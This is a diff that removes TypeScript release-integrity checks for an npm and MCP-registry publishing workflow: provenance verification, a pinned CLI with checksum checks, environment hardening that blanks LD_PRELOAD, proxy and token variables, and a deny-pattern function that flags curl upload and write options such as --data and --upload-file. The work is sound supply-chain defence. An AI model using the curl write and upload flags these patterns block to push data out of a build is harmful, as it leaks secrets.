-  const pathInventoryIndex = verificationRun.indexOf("if ! NPM_CLI_MEMBERS=$(/usr/bin/env -i", sriIndex);
-  const pathInventoryGuardIndex = verificationRun.indexOf(
-    "absolute, escaping, or non-package member path",
-    pathInventoryIndex
-  );
-  const typeInventoryIndex = verificationRun.indexOf(
-    "if ! NPM_CLI_MEMBER_TYPES=$(/usr/bin/env -i",
-    pathInventoryGuardIndex
-  );
-  const typeInventoryGuardIndex = verificationRun.indexOf(
-    "contains a link, device, FIFO, or non-file member",
-    typeInventoryIndex
-  );
-  const extractIndex = verificationRun.indexOf('"$TAR_BIN" --extract --gzip', typeInventoryGuardIndex);
-  const embeddedVersionIndex = verificationRun.indexOf("ACTUAL_NPM_CLI_VERSION=", extractIndex);
-  const installIndex = verificationRun.indexOf('"$NPM_CLI_JS" install', embeddedVersionIndex);
-  const lockIdentityIndex = verificationRun.indexOf(
-    '.packages["node_modules/@oomkapwn/enquire-mcp"].integrity',
-    installIndex
-  );
-  const auditIndex = verificationRun.indexOf(NPM_PROVENANCE_AUDIT_COMMAND, lockIdentityIndex);
-  const auditCleanEnvIndex = verificationRun.lastIndexOf(`/usr/bin/env -i "\${CLEAN_NPM_ENV[@]}"`, auditIndex);
-  const evaluatorIndex = verificationRun.indexOf(NPM_PROVENANCE_EVALUATOR_COMMAND, auditIndex);
-  const evaluatorCleanEnvIndex = verificationRun.lastIndexOf(`/usr/bin/env -i "\${CLEAN_ENV[@]}"`, evaluatorIndex);
-  const evaluatorModeIndex = verificationRun.indexOf('npm-provenance "$PACKAGE_NAME"', evaluatorIndex);
-  const convergenceIndex = verificationRun.indexOf(NPM_PROVENANCE_SUCCESS_CONDITION, evaluatorModeIndex);
-  const verifiedOutputIndex = verificationRun.indexOf("printf 'verified=true\\n'", convergenceIndex);
-  const allRunBodies = steps.map(runBody).join("\n");
-  const verifierWorstCaseSeconds =
-    130 + // pinned CLI download
-    4 * 35 + // SRI, path inventory, type inventory, and extraction
-    610 + // exact consumer install
-    8 * (130 + 35) + // signature audit plus semantic evaluator per read-only attempt
-    7 * 10; // bounded convergence sleeps
-  const verifierReserveCoversWorstCase = 2700 >= verifierWorstCaseSeconds + 300;
-
-  const isExact =
-    publishIndex >= 0 &&
-    verificationIndex === publishIndex + 1 &&
-    (splitWorkflow ? draftIndex >= 0 : draftIndex === verificationIndex + 1) &&
-    publishStep?.id === "npm_publication" &&
-    verificationStep?.id === "npm_provenance" &&
-    Object.entries(contextBindings).every(([name, value]) => publishEnv?.[name] === value) &&
-    Object.entries(verifierBindings).every(([name, value]) => verificationEnv?.[name] === value) &&
-    (splitWorkflow
-      ? publishEnv?.NODE_AUTH_TOKEN === undefined &&
-        !release.includes("secrets.") &&
-        mutationMatchCount(publishRun, "--provenance") === 1 &&
-        mutationMatchCount(publishRun, "NPM_CONFIG_PROVENANCE=true") === 1 &&
-        mutationMatchCount(publishRun, "npm_config_provenance|npm_config_provenance_file") === 1 &&
-        NPM_PROVENANCE_IDENTITY_CARRIERS.every(
-          (carrier) => publishEnv?.[carrier] === "" && mutationMatchCount(publishRun, `--unset=${carrier}`) === 1
-        ) &&
-        !publishRun.includes("--provenance-file") &&
-        npmPublishJob?.needs !== undefined &&
-        JSON.stringify(npmPublishJob.needs) === JSON.stringify(["verify"]) &&
-        JSON.stringify(yamlRecord(npmPublishJob.permissions)) ===
-          JSON.stringify({ actions: "read", contents: "read", "id-token": "write" }) &&
-        JSON.stringify(yamlRecord(npmPublishJob.environment)) === JSON.stringify({ name: "npm-publish" }) &&
-        Number(npmPublishJob["timeout-minutes"]) === 120 &&
-        JSON.stringify(githubReleaseJob?.needs) === JSON.stringify(["verify", "npm_publish"]) &&
-        publishStep?.["working-directory"] === `\${{ runner.temp }}/release-handoff` &&
-        verificationStep?.["working-directory"] === `\${{ runner.temp }}/release-handoff` &&
-        publishRun.includes('PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"')
-      : publishEnv?.NODE_AUTH_TOKEN === `\${{ secrets.NPM_TOKEN }}`) &&
-    verificationEnv?.GH_TOKEN === "" &&
-    verificationEnv?.GITHUB_TOKEN === "" &&
-    verificationEnv?.NODE_AUTH_TOKEN === "" &&
-    verificationEnv?.NPM_TOKEN === "" &&
-    verificationEnv?.ACTIONS_ID_TOKEN_REQUEST_URL === "" &&
-    verificationEnv?.ACTIONS_ID_TOKEN_REQUEST_TOKEN === "" &&
-    verificationEnv?.NPM_CLI_VERSION === "11.18.0" &&
-    verificationEnv?.NPM_CLI_URL === "https://registry.npmjs.org/npm/-/npm-11.18.0.tgz" &&
-    verificationEnv?.NPM_CLI_SRI === NPM_PROVENANCE_CLI_SRI &&
-    verificationEnv?.NPM_CLI_SIZE === "2997746" &&
-    !JSON.stringify(verificationStep).includes("secrets.") &&
-    publishReserveIndex >= 0 &&
-    prewriteTagIndex > publishReserveIndex &&
-    prewriteReadIndex > prewriteTagIndex &&
-    prewriteRehashIndex > prewriteReadIndex &&
-    contextIndex > prewriteRehashIndex &&
-    attemptedIndex > contextIndex &&
-    solePublishIndex > attemptedIndex &&
-    publishOutputIndex > solePublishIndex &&
-    mutationMatchCount(publishRun, NPM_PROVENANCE_CONTEXT_COMMAND) === 1 &&
-    mutationMatchCount(allRunBodies, exactPublishRun) === 1 &&
-    verifierReserveIndex >= 0 &&
-    userConfigIndex > verifierReserveIndex &&
-    globalConfigIndex > userConfigIndex &&
-    configTouchIndex > globalConfigIndex &&
-    configChmodIndex > configTouchIndex &&
-    configGuardIndex > configChmodIndex &&
-    globalConfigBindingIndex > configGuardIndex &&
-    userConfigBindingIndex > globalConfigBindingIndex &&
-    downloadIndex > verifierReserveIndex &&
-    downloadIndex > userConfigBindingIndex &&
-    sizeIndex > downloadIndex &&
-    sriIndex > sizeIndex &&
-    pathInventoryIndex > sriIndex &&
-    pathInventoryGuardIndex > pathInventoryIndex &&
-    typeInventoryIndex > pathInventoryGuardIndex &&
-    typeInventoryGuardIndex > typeInventoryIndex &&
-    extractIndex > typeInventoryGuardIndex &&
-    embeddedVersionIndex > extractIndex &&
-    installIndex > embeddedVersionIndex &&
-    lockIdentityIndex > installIndex &&
-    auditCleanEnvIndex > lockIdentityIndex &&
-    auditIndex > lockIdentityIndex &&
-    auditIndex > auditCleanEnvIndex &&
-    evaluatorCleanEnvIndex > auditIndex &&
-    evaluatorIndex > auditIndex &&
-    evaluatorIndex > evaluatorCleanEnvIndex &&
-    evaluatorModeIndex > evaluatorIndex &&
-    convergenceIndex > evaluatorModeIndex &&
-    verifiedOutputIndex > convergenceIndex &&
-    verificationRun.startsWith(
-      "set -euo pipefail\nbuiltin unset -v GH_TOKEN GITHUB_TOKEN NODE_AUTH_TOKEN NPM_TOKEN\n" +
-        "builtin unset -v ACTIONS_ID_TOKEN_REQUEST_URL ACTIONS_ID_TOKEN_REQUEST_TOKEN"
-    ) &&
-    verificationRun.includes("/usr/bin/env -i PATH=/usr/bin:/bin /usr/bin/mktemp -d") &&
-    verificationRun.includes("AWK_BIN=$(type -P awk)") &&
-    verificationRun.includes('NPM_USERCONFIG="$VERIFY_ROOT/user.npmrc"') &&
-    verificationRun.includes('NPM_GLOBALCONFIG="$VERIFY_ROOT/global.npmrc"') &&
-    verificationRun.includes(
-      `/usr/bin/env -i "\${CLEAN_ENV[@]}" /usr/bin/touch "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"`
-    ) &&
-    verificationRun.includes(
-      `/usr/bin/env -i "\${CLEAN_ENV[@]}" /bin/chmod 600 "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"`
-    ) &&
-    verificationRun.includes('[ "$NPM_USERCONFIG" = "$NPM_GLOBALCONFIG" ]') &&
-    verificationRun.includes('"NPM_CONFIG_IGNORE_SCRIPTS=true"') &&
-    verificationRun.includes('"NPM_CONFIG_PREFER_ONLINE=true"') &&
-    verificationRun.includes('"NPM_CONFIG_USERCONFIG=$NPM_USERCONFIG"') &&
-    verificationRun.includes('"NPM_CONFIG_GLOBALCONFIG=$NPM_GLOBALCONFIG"') &&
-    !verificationRun.includes("NPM_CONFIG_USERCONFIG=/dev/null") &&
-    !verificationRun.includes("NPM_CONFIG_GLOBALCONFIG=/dev/null") &&
-    verificationRun.includes("--max-filesize 4194304 --retry 0") &&
-    verificationRun.includes('[ "$NPM_CLI_ACTUAL_SIZE" != "$NPM_CLI_SIZE" ]') &&
-    verificationRun.includes('[ "$NPM_CLI_ACTUAL_SRI" != "$NPM_CLI_SRI" ]') &&
-    verificationRun.includes("--list --gzip") &&
-    verificationRun.includes("--absolute-names --quoting-style=escape") &&
-    verificationRun.includes("$0 !~ /^package\\//") &&
-    verificationRun.includes("$0 ~ /(^|\\/)\\.\\.?(\\/|$)/") &&
-    verificationRun.includes("$0 ~ /\\/\\//") &&
-    verificationRun.includes("$0 ~ /\\\\/") &&
-    verificationRun.includes("seen[$0]++") &&
-    verificationRun.includes(`/usr/bin/env -i "\${CLEAN_ENV[@]}" "$AWK_BIN"`) &&
-    verificationRun.includes("--list --verbose --gzip") &&
-    verificationRun.includes("--absolute-names --numeric-owner --quoting-style=escape") &&
-    verificationRun.includes('substr($0, 1, 1) != "-"') &&
-    verificationRun.includes('substr($0, 1, 1) != "d"') &&
-    verificationRun.includes('[ "$ACTUAL_NPM_CLI_VERSION" != "$NPM_CLI_VERSION" ]') &&
-    verificationRun.includes(
-      "--save-exact --package-lock=true --ignore-scripts --no-audit --no-fund --omit=optional"
-    ) &&
-    mutationMatchCount(verificationRun, '"$TIMEOUT_BIN" --kill-after=10s 120s "$CURL_BIN"') === 1 &&
-    mutationMatchCount(verificationRun, '"$TIMEOUT_BIN" --kill-after=5s 30s') === 5 &&
-    mutationMatchCount(verificationRun, '"$TIMEOUT_BIN" --kill-after=10s 600s "$NODE_BIN" "$NPM_CLI_JS" install') ===
-      1 &&
-    mutationMatchCount(verificationRun, NPM_PROVENANCE_AUDIT_COMMAND) === 1 &&
-    mutationMatchCount(verificationRun, NPM_PROVENANCE_EVALUATOR_COMMAND) === 1 &&
-    verificationRun.includes("--json --include-attestations --omit=optional --registry=https://registry.npmjs.org/") &&
-    verificationRun.includes("--fetch-retries=0 --fetch-timeout=60000 --prefer-online") &&
-    mutationMatchCount(verificationRun, '"NPM_CONFIG_PREFER_ONLINE=true"') === 1 &&
-    mutationMatchCount(verificationRun, "--prefer-online") === 1 &&
-    verificationRun.includes("for (( attempt=1; attempt<=8; attempt++ )); do") &&
-    verificationRun.includes('[ "$attempt" -lt 8 ]') &&
-    verificationRun.includes("attempt $attempt/8") &&
-    verificationRun.includes("/bin/sleep 10") &&
-    verifierReserveCoversWorstCase &&
-    !/(?:^|\s)(?:npm|"\$NPM_BIN"|\$NPM_BIN)\s+(?:publish|unpublish|dist-tag)\b/mu.test(verificationRun);
-  return isExact ? [] : [NPM_PROVENANCE_CONTRACT_PROBLEM];
-}
-
-function npmProvenanceEvaluatorProblems(integrity: string): string[] {
-  const isExact =
-    integrity.includes("export function evaluateNpmProvenanceContext") &&
-    integrity.includes("export function evaluateNpmProvenanceAttestations") &&
-    integrity.includes('eventName: "push"') &&
-    integrity.includes("workflowSha: expectedSourceSha") &&
-    integrity.includes("statement.subject.length !== 1") &&
-    integrity.includes("subject.name !== expectedPurl || digest.sha512 !== expectedSha512") &&
-    integrity.includes("predicateType === NPM_PROVENANCE_IDENTITY.publishPredicateType") &&
-    integrity.includes('["publicKey", "tlogEntries", "timestampVerificationData"]') &&
-    integrity.includes('["x509CertificateChain", "tlogEntries", "timestampVerificationData"]') &&
-    integrity.includes("verified.tlogEntries.length === 0") &&
-    integrity.includes("!isRecord(verified.timestampVerificationData)") &&
-    integrity.includes("/^SHA256:[A-Za-z0-9+/]{43}$/u.test(publicKey.hint)") &&
-    integrity.includes("keyid !== publicKey.hint") &&
-    integrity.includes("chain.certificates.length !== 1") &&
-    integrity.includes("decodeCanonicalBase64(certificate.rawBytes") &&
-    integrity.includes('import { X509Certificate } from "node:crypto";') &&
-    integrity.includes("leafCertificate = new X509Certificate(certificateDer);") &&
-    integrity.includes(`leafCertificate.subjectAltName !== \`URI:\${expectedSignerUri}\``) &&
-    integrity.includes('const FULCIO_GITHUB_ACTIONS_ISSUER = "https://token.actions.githubusercontent.com";') &&
-    integrity.includes('const FULCIO_ISSUER_OID_LEGACY = Buffer.from("2b0601040183bf300101", "hex");') &&
-    integrity.includes('const FULCIO_ISSUER_OID_V2 = Buffer.from("2b0601040183bf300108", "hex");') &&
-    integrity.includes("function readDerElement(bytes, offset, limit, label)") &&
-    integrity.includes("function decodeCanonicalDerUtf8String(bytes, label)") &&
-    integrity.includes("function assertExactFulcioOidcIssuer(certificateDer, label)") &&
-    integrity.includes("lengthOctets === 0 || lengthOctets > 4 || contentStart + lengthOctets > limit") &&
-    integrity.includes("bytes[contentStart] === 0") &&
-    integrity.includes("contentLength < 128") &&
-    integrity.includes("contentEnd > limit") &&
-    integrity.includes("value.tag !== 0x0c || value.next !== bytes.length") &&
-    integrity.includes('!Buffer.from(decoded, "utf8").equals(encoded)') &&
-    integrity.includes("certificate.tag !== 0x30 || certificate.next !== certificateDer.length") &&
-    integrity.includes("signatureValue.next !== certificate.contentEnd") &&
-    integrity.includes(`\`\${label} TBSCertificate\``) &&
-    integrity.includes("field.tag !== 0xa3 || field.next !== tbs.contentEnd") &&
-    integrity.includes("extensions.tag !== 0x30 || extensions.next !== field.contentEnd") &&
-    integrity.includes("while (cursor < extensions.contentEnd)") &&
-    integrity.includes("oid.tag !== 0x06") &&
-    integrity.includes("value.tag !== 0x04 || value.next !== extension.contentEnd") &&
-    integrity.includes("oidBytes.equals(FULCIO_ISSUER_OID_LEGACY)") &&
-    integrity.includes('valueBytes.toString("utf8") !== FULCIO_GITHUB_ACTIONS_ISSUER') &&
-    integrity.includes('Buffer.from(FULCIO_GITHUB_ACTIONS_ISSUER, "utf8").equals(valueBytes)') &&
-    integrity.includes("oidBytes.equals(FULCIO_ISSUER_OID_V2)") &&
-    integrity.includes("decodeCanonicalDerUtf8String(valueBytes") &&
-    integrity.includes("legacyIssuerCount > 1") &&
-    integrity.includes("v2IssuerCount > 1") &&
-    integrity.includes("legacyIssuerCount + v2IssuerCount === 0") &&
-    integrity.includes("assertExactFulcioOidcIssuer(certificateDer, label);") &&
-    integrity.includes(`\`\${NPM_PROVENANCE_IDENTITY.workflowPath}@refs/tags/\${expected.tag}\``) &&
-    integrity.includes("decodeNpmAttestationWrapper(target.attestationBundles[index], index, expectedSignerUri)") &&
-    integrity.includes("    expectedSignerUri,\n    label\n  );") &&
-    integrity.includes('keyid !== ""') &&
-    integrity.includes("statement.predicateType !== item.predicateType") &&
-    integrity.includes("report.invalid.length !== 0") &&
-    integrity.includes("report.missing.length !== 0") &&
-    integrity.includes("report.verified.filter((entry) => entry.name === expected.name)") &&
-    integrity.includes("targets.length !== 1") &&
-    integrity.includes("target.attestationBundles.length !== 2") &&
-    integrity.includes("statements.has(decoded.predicateType)") &&
-    integrity.includes("const statement = decodeCanonicalBase64Json") &&
-    integrity.includes('assertCanonicalPositiveDecimal(invocationMatch[1], "signed npm provenance run id")') &&
-    integrity.includes(
-      "expected.publishAttempted && (runId !== expected.currentRunId || runAttempt !== expected.currentRunAttempt)"
-    ) &&
-    integrity.includes("fresh npm publication provenance does not match the current workflow invocation") &&
-    integrity.includes('} else if (mode === "npm-provenance-context")') &&
-    integrity.includes('} else if (mode === "npm-provenance")');
-  return isExact ? [] : [NPM_PROVENANCE_CONTRACT_PROBLEM];
-}
-
-function mcpRegistryEvaluatorProblems(integrity: string): string[] {
-  const isExact =
-    integrity.includes('import { isDeepStrictEqual } from "node:util";') &&
-    integrity.includes('apiBase: "https://registry.modelcontextprotocol.io/v0.1/servers"') &&
-    integrity.includes('schema: "https://static.modelcontextprotocol.io/schemas/2025-12-11/server.schema.json"') &&
-    integrity.includes("export function evaluateMcpRegistryState(input, phase)") &&
-    integrity.includes('phase !== "preflight" && phase !== "convergence"') &&
-    integrity.includes("const match = /^(0|[1-9]\\d*)\\.(0|[1-9]\\d*)\\.(0|[1-9]\\d*)$/u.exec(value);") &&
-    integrity.includes("Array.from(server.description).length > 100\n  )") &&
-    mutationMatchCount(integrity, "server.$schema !== MCP_REGISTRY_IDENTITY.schema") === 2 &&
-    integrity.includes('transport.type !== "stdio"') &&
-    integrity.includes("function assertObservedMcpRegistryServerSchema(server, label)") &&
-    mutationMatchCount(integrity, "assertObservedMcpRegistryServerSchema") === 2 &&
-    integrity.includes('for (const field of ["runtimeArguments", "packageArguments"])') &&
-    integrity.includes("packageEntry.environmentVariables") &&
-    integrity.includes("function assertCanonicalExpectedMcpRegistryManifest(server, label)") &&
-    integrity.includes(
-      '["$schema", "name", "title", "description", "websiteUrl", "repository", "version", "packages"]'
-    ) &&
-    integrity.includes("packageEntry.runtimeArguments.length !== 2") &&
-    integrity.includes('["type", "valueHint", "value", "description", "isRequired", "format"]') &&
-    integrity.includes('["type", "name", "description", "isRequired", "format"]') &&
-    integrity.includes('assertCanonicalExpectedMcpRegistryManifest(server, "expected local server manifest")') &&
-    integrity.includes('assertExactRecord(input, ["expected", "exact", "latest"]') &&
-    integrity.includes('["requestUrl", "curlExit", "httpStatus", "contentType", "body"]') &&
-    integrity.includes("encodeURIComponent(expected.package.mcpName)") &&
-    mutationMatchCount(integrity, "?include_deleted=true") === 2 &&
-    integrity.includes('envelope.contentType !== "application/json"') &&
-    integrity.includes('envelope.contentType !== "application/problem+json"') &&
-    integrity.includes('["detail", "status", "title"]') &&
-    integrity.includes('problem.detail !== "Server not found"') &&
-    integrity.includes('problem.status !== 404 || problem.title !== "Not Found"') &&
-    integrity.includes('["isLatest", "publishedAt", "status", "statusChangedAt"]') &&
-    integrity.includes('["active", "deprecated", "deleted"]') &&
-    integrity.includes('typeof metadata.isLatest !== "boolean"') &&
-    integrity.includes("assertRfc3339Timestamp(metadata.publishedAt") &&
-    integrity.includes("assertRfc3339Timestamp(metadata.statusChangedAt") &&
-    integrity.includes(
-      '(typeof metadata.statusMessage !== "string" || Array.from(metadata.statusMessage).length > 500)\n  )'
-    ) &&
-    integrity.includes('observation.official.status === "deleted"') &&
-    integrity.includes('observation.official.status === "deprecated"') &&
-    integrity.includes("!isDeepStrictEqual(exact.server, expected.server)") &&
-    integrity.includes("!isDeepStrictEqual(latest.server, expected.server)") &&
-    integrity.includes("!isDeepStrictEqual(exact.response, latest.response)") &&
-    integrity.includes('phase === "convergence" && (status === 429 || status >= 500)') &&
-    integrity.includes('} else if (mode === "mcp-registry-state")') &&
-    integrity.includes("evaluateMcpRegistryState(payload, first)");
-  return isExact ? [] : [MCP_REGISTRY_EVALUATOR_CONTRACT_PROBLEM];
-}
-
-const MCP_REGISTRY_WORK_ROOT_INIT = 'WORK_ROOT=$(/usr/bin/mktemp -d "$RUNNER_TEMP/enquire-mcp-registry.XXXXXX")';
-const MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C = "$'%{http_code}\\n%{content_type}'";
-const MCP_REGISTRY_LEGACY_EXACT_STEP_ENV: Readonly<Record<string, string>> = Object.freeze({
-  BASH_ENV: "",
-  ENV: "",
-  SHELLOPTS: "",
-  PS4: "",
-  LD_PRELOAD: "",
-  LD_LIBRARY_PATH: "",
-  LD_AUDIT: "",
-  LD_DEBUG_OUTPUT: "",
-  LD_PROFILE: "",
-  GLIBC_TUNABLES: "",
-  TAR_OPTIONS: "",
-  OPENSSL_CONF: "",
-  NODE_DEBUG: "",
-  GODEBUG: "",
-  NODE_TLS_REJECT_UNAUTHORIZED: "1",
-  GH_HOST: "github.com",
-  GH_HTTP_UNIX_SOCKET: "",
-  HTTPS_PROXY: "",
-  HTTP_PROXY: "",
-  ALL_PROXY: "",
-  CURL_CA_BUNDLE: "",
-  SSL_CERT_FILE: "",
-  SSL_CERT_DIR: "",
-  NODE_EXTRA_CA_CERTS: "",
-  NODE_OPTIONS: "",
-  GH_TOKEN: `\${{ secrets.GITHUB_TOKEN }}`,
-  RELEASE_JOB_DEADLINE_EPOCH: `\${{ steps.deadline.outputs.epoch }}`,
-  EXPECTED_VERSION: `\${{ steps.npm_publication.outputs.version }}`,
-  EXPECTED_SOURCE_SHA: `\${{ steps.npm_publication.outputs.source_sha }}`,
-  EXPECTED_TAG: `\${{ steps.npm_publication.outputs.tag }}`,
-  NPM_PROVENANCE_VERIFIED: `\${{ steps.npm_provenance.outputs.verified }}`
-});
-const MCP_REGISTRY_EXACT_STEP_ENV: Readonly<Record<string, string>> = Object.freeze({
-  BASH_ENV: "",
-  ENV: "",
-  SHELLOPTS: "",
-  PS4: "",
-  LD_PRELOAD: "",
-  LD_LIBRARY_PATH: "",
-  NODE_OPTIONS: "",
-  NODE_TLS_REJECT_UNAUTHORIZED: "1",
-  GH_TOKEN: `\${{ github.token }}`,
-  RELEASE_JOB_DEADLINE_EPOCH: `\${{ needs.verify.outputs.deadline_epoch }}`,
-  EXPECTED_VERSION: `\${{ needs.verify.outputs.version }}`,
-  EXPECTED_SOURCE_SHA: `\${{ needs.verify.outputs.source_sha }}`,
-  EXPECTED_TAG: `\${{ needs.verify.outputs.tag }}`,
-  NPM_PROVENANCE_VERIFIED: `\${{ needs.npm_publish.outputs.provenance_verified }}`
-});
-const MCP_REGISTRY_LEGACY_EXACT_STEP_METADATA: Readonly<YamlRecord> = Object.freeze({
-  name: MCP_REGISTRY_STEP_NAME,
-  if: "steps.dist_tag.outputs.tag == 'latest'",
-  shell: "/bin/bash --noprofile --norc -p -e -o pipefail {0}",
-  env: MCP_REGISTRY_LEGACY_EXACT_STEP_ENV
-});
-const MCP_REGISTRY_EXACT_STEP_METADATA: Readonly<YamlRecord> = Object.freeze({
-  name: MCP_REGISTRY_STEP_NAME,
-  shell: "/bin/bash --noprofile --norc -p -e -o pipefail {0}",
-  env: MCP_REGISTRY_EXACT_STEP_ENV,
-  "working-directory": `\${{ runner.temp }}/release-handoff`
-});
-const MCP_REGISTRY_SPLIT_HANDOFF_SNAPSHOT_BLOCK = [
-  'PACKAGE_JSON_SNAPSHOT="$PWD/package.json"',
-  'SERVER_JSON_SNAPSHOT="$PWD/server.json"',
-  'EVALUATOR="$PWD/scripts/check-release-integrity.mjs"',
-  'for SNAPSHOT in "$PACKAGE_JSON_SNAPSHOT" "$SERVER_JSON_SNAPSHOT" "$EVALUATOR"; do',
-  '  if [ ! -f "$SNAPSHOT" ] || [ -L "$SNAPSHOT" ]; then',
-  '    echo "::error::Verified Registry handoff input is missing, non-regular, or a symlink"',
-  "    exit 1",
-  "  fi",
-  "done"
-].join("\n");
-const MCP_REGISTRY_LEGACY_CHECKOUT_SNAPSHOT_BLOCK = [
-  'PACKAGE_JSON_SNAPSHOT="$WORK_ROOT/package.json"',
-  'SERVER_JSON_SNAPSHOT="$WORK_ROOT/server.json"',
-  'EVALUATOR="$GITHUB_WORKSPACE/scripts/check-release-integrity.mjs"',
-  'if [ ! -f "$EVALUATOR" ] || [ -L "$EVALUATOR" ]; then',
-  '  echo "::error::Registry evaluator is missing, non-regular, or a symlink"',
-  "  exit 1",
-  "fi",
-  "registry_git() {",
-  '  "$TIMEOUT_BIN" --kill-after=3s 15s /usr/bin/env -i \\',
-  "    PATH=/usr/bin:/bin GIT_CONFIG_NOSYSTEM=1 GIT_CONFIG_SYSTEM=/dev/null \\",
-  "    GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_COUNT=0 GIT_NO_LAZY_FETCH=1 \\",
-  "    GIT_NO_REPLACE_OBJECTS=1 GIT_OPTIONAL_LOCKS=0 GIT_TERMINAL_PROMPT=0 \\",
-  '    /usr/bin/git -C "$GITHUB_WORKSPACE" --no-pager --no-replace-objects "$@"',
-  "}",
-  'if [ "$(registry_git rev-parse HEAD)" != "$SOURCE_SHA" ] ||',
-  '   ! registry_git diff --quiet "$SOURCE_SHA" -- package.json server.json; then',
-  '  echo "::error::Tracked Registry manifests differ from the exact npm source"',
-  "  exit 1",
-  "fi",
-  "for MANIFEST in package.json server.json; do",
-  '  if [ ! -f "$GITHUB_WORKSPACE/$MANIFEST" ] || [ -L "$GITHUB_WORKSPACE/$MANIFEST" ]; then',
-  '    echo "::error::$MANIFEST is missing, non-regular, or a symlink"',
-  "    exit 1",
-  "  fi",
-  '  SNAPSHOT="$WORK_ROOT/$MANIFEST"',
-  '  /bin/cp -- "$GITHUB_WORKSPACE/$MANIFEST" "$SNAPSHOT"',
-  '  /bin/chmod 0400 "$SNAPSHOT"',
-  '  if [ "$(registry_git rev-parse "$SOURCE_SHA:$MANIFEST")" != "$(registry_git hash-object "$SNAPSHOT")" ]; then',
-  '    echo "::error::$MANIFEST snapshot differs from the exact source blob"',
-  "    exit 1",
-  "  fi",
-  "done",
-  'if ! registry_git diff --quiet "$SOURCE_SHA" -- package.json server.json; then',
-  '  echo "::error::Tracked Registry manifests changed during snapshot"',
-  "  exit 1",
-  "fi"
-].join("\n");
-
-function logicalShellLines(run: string): string[] {
-  return run
-    .split(/\\\r?\n/u)
-    .join("")
-    .split("\n")
-    .map((line) => line.trim());
-}
-
-/**
- * Normalize layout-only spacing for positive inventories after shell
- * continuations have already been joined byte-faithfully for token scans.
- */
-function canonicalLogicalShellIdentifierInventory(run: string, identifier: string): string[] {
-  return logicalShellLines(run)
-    .filter((line) => line.includes(identifier))
-    .map((line) => line.split(/[ \t]+/u).join(" "));
-}
-
-function conservativeShellLexicalLine(line: string): string {
-  return line.split(/["'\\]/u).join("");
-}
-
-function rawLogicalNodeTokenInventory(run: string): string[] {
-  return logicalShellLines(run).filter((line) => /\bnode\b/u.test(conservativeShellLexicalLine(line)));
-}
-
-function hasExactEmptyEnvironmentReference(run: string, environment: Readonly<Record<string, unknown>>): boolean {
-  const exactEmptyNames = new Set(
-    Object.entries(environment)
-      .filter(([, value]) => value === "")
-      .map(([name]) => name)
-  );
-  for (const match of run.matchAll(/[A-Za-z_][A-Za-z0-9_]*/gu)) {
-    const name = match[0];
-    if (exactEmptyNames.has(name)) return true;
-  }
-  return false;
-}
-
-function ansiCQuoteInventory(run: string): string[] {
-  return run.match(/\$'(?:\\[\s\S]|[^'\\])*'/gu) ?? [];
-}
-
-const MCP_REGISTRY_CURL_LOGICAL_INVENTORY = [
-  "CURL_BIN=$(type -P curl)",
-  'response=$(deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable ' +
-    "--silent --show-error --proxy '' --connect-timeout 10 --max-time 30 " +
-    "--max-filesize 1048576 --retry 0 --proto '=https' --tlsv1.2 " +
-    "--header 'Accept: application/json, application/problem+json' " +
-    `--header 'Cache-Control: no-cache' --output "$body_file" --write-out ${MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C} "$url")`,
-  'deadline_timeout 70 10 "MCP publisher download" "$CURL_BIN" --disable --fail ' +
-    "--silent --show-error --proxy '' --connect-timeout 10 --max-time 60 " +
-    '--max-filesize "$MCP_PUBLISHER_SIZE" --retry 0 --location --max-redirs 1 ' +
-    "--proto '=https' --proto-redir '=https' --tlsv1.2 " +
-    '--output "$MCP_PUBLISHER_ARCHIVE" "$MCP_PUBLISHER_URL"'
-];
-
-const MCP_REGISTRY_NODE_LOGICAL_INVENTORY = [
-  "NODE_BIN=$(type -P node)",
-  'printf \'%s\' "$payload" | deadline_timeout 15 10 "MCP Registry evaluator" /usr/bin/env -i ' +
-    'HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin NODE_TLS_REJECT_UNAUTHORIZED=1 ' +
-    '"$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"'
-];
-const MCP_REGISTRY_RAW_NODE_LOGICAL_INVENTORY = ["NODE_BIN=$(type -P node)"];
-
-/**
- * Conservatively reject literal or commonly shell-composed write tokens across
- * the complete release step. The exact work-root initializer is the sole
- * reviewed non-network use of `-d`; quoted/diagnostic occurrences fail closed.
- */
-function hasForbiddenRegistryWriteArguments(run: string): boolean {
-  const ansiCQuotes = ansiCQuoteInventory(run);
-  if (ansiCQuotes.some((quote) => quote !== MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C)) return true;
-  return logicalShellLines(run).some((line) => {
-    if (line === MCP_REGISTRY_WORK_ROOT_INIT) return false;
-    const lexicalLine = conservativeShellLexicalLine(line);
-    return (
-      /(?:(?:--request|--method)(?:=|\s+)|-X\s*)(?:POST|PUT|PATCH|DELETE)\b/iu.test(lexicalLine) ||
-      /\$\{[A-Za-z_][A-Za-z0-9_]*(?::?[-=+?])(?:POST|PUT|PATCH|DELETE)\}/iu.test(lexicalLine) ||
-      /\$\{[A-Za-z_][A-Za-z0-9_]*(?::?[-=+?])(?:--data(?:-ascii|-binary|-raw|-urlencode)?|--upload-file|--form(?:-string)?|--json|--config|--expand-[A-Za-z0-9-]+)(?=[=}\s])/u.test(
-        lexicalLine
-      ) ||
-      /\$\{[A-Za-z_][A-Za-z0-9_]*(?::?[-=+?])-[A-Za-z0-9#:]*[dFTKX][^}\s]*\}/u.test(lexicalLine) ||
-      /(?:^|[\s(=:$])(?:POST|PUT|PATCH|DELETE)(?=[\s);,]|$)/iu.test(lexicalLine) ||
-      /(?:^|[\s(=:$])--data(?:-ascii|-binary|-raw|-urlencode)?(?:=|\s)/iu.test(lexicalLine) ||
-      /(?:^|[\s(=:$])--upload-file(?:=|\s)/u.test(lexicalLine) ||
-      /(?:^|[\s(=:$])-[A-Za-z0-9#:]*[dFTKX]\S*(?=\s|$)/u.test(lexicalLine) ||
-      /(?:^|[\s(=:$])(?:--form|--form-string|--json)(?:=|\s)/u.test(lexicalLine) ||
-      /(?:^|[\s(=:$])--(?:config|expand-[A-Za-z0-9-]+)(?:=|\s)/u.test(lexicalLine)
-    );
-  });
-}
-
